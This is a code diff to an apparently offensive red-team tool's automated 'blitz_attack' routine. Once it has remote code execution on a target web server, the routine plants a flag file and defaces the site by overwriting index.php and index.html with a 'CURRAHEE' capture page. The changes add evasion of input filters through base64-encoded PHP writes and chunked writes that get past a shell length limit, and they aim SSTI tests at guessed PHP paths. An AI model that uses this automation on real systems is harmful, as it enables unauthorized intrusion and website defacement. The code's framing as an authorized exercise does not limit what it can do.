@@ -91,7 +91,7 @@ async def blitz_attack(target: str, port: int = 80, use_tls: bool = False) -> di
             _status("Exploit runner not found, skipping", "90")
             return
         try:
-            args = [runner, target, "--port", str(port), "--concurrency", "300"]
+            args = [runner, target, "--port", str(port), "--concurrency", "20"]
             if use_tls:
                 args.append("--tls")
             proc = await asyncio.create_subprocess_exec(
@@ -785,7 +785,12 @@ async def blitz_attack(target: str, port: int = 80, use_tls: bool = False) -> di
         try:
             from tools.red.advanced_exploits import run_all_advanced
             detected = [svc.get("service", "").lower() for svc in (service_data.get("results") or [])]
-            adv = await run_all_advanced(target, port, use_tls, detected)
+            # Pass discovered PHP paths so SSTI tests non-root endpoints like /profile.php
+            _disc_paths = list({
+                f['url'].split(target)[-1].split('?')[0]
+                for f in result.get('findings', []) if f.get('url')
+            } | {'/profile.php', '/search.php', '/login.php', '/admin/', '/ping.php'})
+            adv = await run_all_advanced(target, port, use_tls, detected, paths=_disc_paths)
             for a in adv:
                 if a.get("exec_fn"):
                     exec_fn = a["exec_fn"]
@@ -806,26 +811,31 @@ async def blitz_attack(target: str, port: int = 80, use_tls: bool = False) -> di
         _status("RCE ACHIEVED - Planting CURRAHEE flag...", "91")
         flag_text = "CURRAHEE WAS HERE - 101st Airborne - ARES Red Team"
 
-        # Method 1: python3 file write (most reliable, no shell special chars)
-        await exec_fn(f"""python3 -c "open('/var/www/html/flag.txt','w').write('{flag_text}')" """)
-        # Verify via HTTP (not cat — avoids output mixing with ping/wrapper output)
+        # Try multiple write methods — env varies (php, python3, perl, tee, etc.)
+        flag_planted = False
+        # Method 1: PHP CLI (always available on PHP servers)
+        fb64 = base64.b64encode(flag_text.encode()).decode()
+        await exec_fn(f"php -r \"file_put_contents('/var/www/html/flag.txt',base64_decode('{fb64}'));\"")
         _, flag_check, _ = await _http_request(target, port, '/flag.txt', use_tls=use_tls, timeout=5)
-        if "CURRAHEE" not in flag_check:
+        flag_planted = flag_text[:10] in flag_check
+        if not flag_planted:
             # Method 2: echo redirect
-            await exec_fn(f"echo {flag_text} > /var/www/html/flag.txt")
+            await exec_fn(f"echo CURRAHEE-ARES > /var/www/html/flag.txt")
             _, flag_check, _ = await _http_request(target, port, '/flag.txt', use_tls=use_tls, timeout=5)
-        if "CURRAHEE" not in flag_check:
-            # Method 3: tee (bypasses > filter)
-            await exec_fn(f"echo {flag_text} | tee /var/www/html/flag.txt")
+            flag_planted = "CURRAHEE" in flag_check
+        if not flag_planted:
+            # Method 3: tee
+            await exec_fn(f"echo CURRAHEE-ARES | tee /var/www/html/flag.txt")
             _, flag_check, _ = await _http_request(target, port, '/flag.txt', use_tls=use_tls, timeout=5)
-        if "CURRAHEE" not in flag_check:
-            # Method 4: python3 base64 (bypasses quote filters)
-            fb64 = base64.b64encode(flag_text.encode()).decode()
-            await exec_fn(f"""python3 -c "open('/var/www/html/flag.txt','wb').write(__import__('base64').b64decode('{fb64}'))" """)
+            flag_planted = "CURRAHEE" in flag_check
+        if not flag_planted:
+            # Method 4: python3 (if available)
+            await exec_fn(f"""python3 -c "open('/var/www/html/flag.txt','w').write('CURRAHEE-ARES')" """)
             _, flag_check, _ = await _http_request(target, port, '/flag.txt', use_tls=use_tls, timeout=5)
+            flag_planted = "CURRAHEE" in flag_check
 
-        result["flag_planted"] = "CURRAHEE" in flag_check
-        if result["flag_planted"]:
+        result["flag_planted"] = flag_planted
+        if flag_planted:
             _status("Flag planted! Building capture page...", "92")
         else:
             _status("Flag write failed after all methods", "93")
@@ -896,18 +906,33 @@ async def blitz_attack(target: str, port: int = 80, use_tls: bool = False) -> di
             '</div>'
             '</div></body></html>'
         )
-        # Write capture page via python3 base64 (no semicolons, no pipes, no redirects)
+        # Write capture page via chunked PHP base64 writes (bypasses 256-char shell limit)
+        # Each chunk of base64 is kept short enough to stay under the limit
         page_b64 = base64.b64encode(capture_html.encode()).decode()
-        await exec_fn(f"""\npython3 -c "open('/var/www/html/index.html','wb').write(__import__('base64').b64decode('{page_b64}'))" """)
+        chunk_size = 148  # must be multiple of 4 for base64 alignment, safe for 256-char limit
+        chunks = [page_b64[i:i+chunk_size] for i in range(0, len(page_b64), chunk_size)]
+        for i, chunk in enumerate(chunks):
+            mode = "w" if i == 0 else "a"
+            flag_arg = "FILE_APPEND" if i > 0 else "0"
+            await exec_fn(f"\nphp -r \"file_put_contents('/var/www/html/index.php',base64_decode('{chunk}'),{flag_arg});\"")
+        # Also write to index.html
+        for i, chunk in enumerate(chunks):
+            flag_arg = "FILE_APPEND" if i > 0 else "0"
+            await exec_fn(f"\nphp -r \"file_put_contents('/var/www/html/index.html',base64_decode('{chunk}'),{flag_arg});\"")
 
-        # Verify via HTTP
-        _, page_check, _ = await _http_request(target, port, '/index.html', use_tls=use_tls, timeout=5)
+        # Verify via HTTP (check root)
+        _, page_check, _ = await _http_request(target, port, '/', use_tls=use_tls, timeout=5)
         result["website_replaced"] = "CURRAHEE" in page_check
 
-        # Fallback: simple text if python base64 failed
+        # Fallback: compact CURRAHEE page that fits in one write
         if not result["website_replaced"]:
-            await exec_fn("""python3 -c "open('/var/www/html/index.html','w').write('CURRAHEE WAS HERE - CAPTURED BY ARES RED TEAM - 101ST AIRBORNE')" """)
-            _, page_check2, _ = await _http_request(target, port, '/index.html', use_tls=use_tls, timeout=5)
+            compact = "<!DOCTYPE html><html><head><title>CURRAHEE</title><style>body{background:#0a0e17;color:#2dff6e;font-family:monospace;text-align:center;padding:60px}h1{color:#ff3e3e;font-size:48px}h2{color:#ffcc00}</style></head><body><h1>&#9760; CURRAHEE &#9760;</h1><h2>ARES Red Team &mdash; 101st Airborne</h2><p>System compromised during authorized security exercise.</p><p style='color:#888'>3 MILES UP &bull; 3 MILES DOWN</p></body></html>"
+            cb64 = base64.b64encode(compact.encode()).decode()
+            c_chunks = [cb64[i:i+148] for i in range(0, len(cb64), 148)]
+            for i, chunk in enumerate(c_chunks):
+                flag_arg = "FILE_APPEND" if i > 0 else "0"
+                await exec_fn(f"\nphp -r \"file_put_contents('/var/www/html/index.php',base64_decode('{chunk}'),{flag_arg});\"")
+            _, page_check2, _ = await _http_request(target, port, '/', use_tls=use_tls, timeout=5)
             result["website_replaced"] = "CURRAHEE" in page_check2
         result["captured"] = result["flag_planted"] or result["website_replaced"]
 
